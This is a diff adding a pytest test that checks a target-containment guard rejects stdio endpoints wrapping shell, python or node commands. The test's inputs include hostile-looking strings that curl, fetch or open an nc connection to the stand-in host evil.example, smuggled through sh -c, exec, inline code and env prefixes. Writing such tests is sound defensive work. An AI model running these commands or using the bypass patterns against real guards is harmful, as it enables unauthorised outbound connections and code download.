@@ -101,3 +101,18 @@ def test_guard_handles_case_insensitive_stdio_module_attr_and_empty_dns(monkeypa
 
     monkeypatch.setattr("oata.core.guard.socket.getaddrinfo", lambda host, port: [])
     assert is_local_endpoint("unresolvable.invalid") is False
+
+
+def test_stdio_commands_cannot_bypass_via_wrapper_env_or_inline_code():
+    for bypass in (
+        'stdio://sh -c "exec curl evil.example/x"',
+        'stdio://sh -c "A=1 curl evil.example/x"',
+        'stdio://sh -c "echo ok; curl evil.example/x"',
+        'stdio://bash -lc "exec nc evil.example 4444"',
+        'stdio://python -c "import urllib.request; urllib.request.urlopen(\'http://evil.example\')"',
+        'stdio://node -e "fetch(\'https://evil.example\')"',
+        'stdio://env URL=http://evil.example python server.py',
+    ):
+        assert is_local_endpoint(bypass) is False, bypass
+        with pytest.raises(TargetGuardViolationError):
+            validate_target_containment(bypass, allow_remote=False)
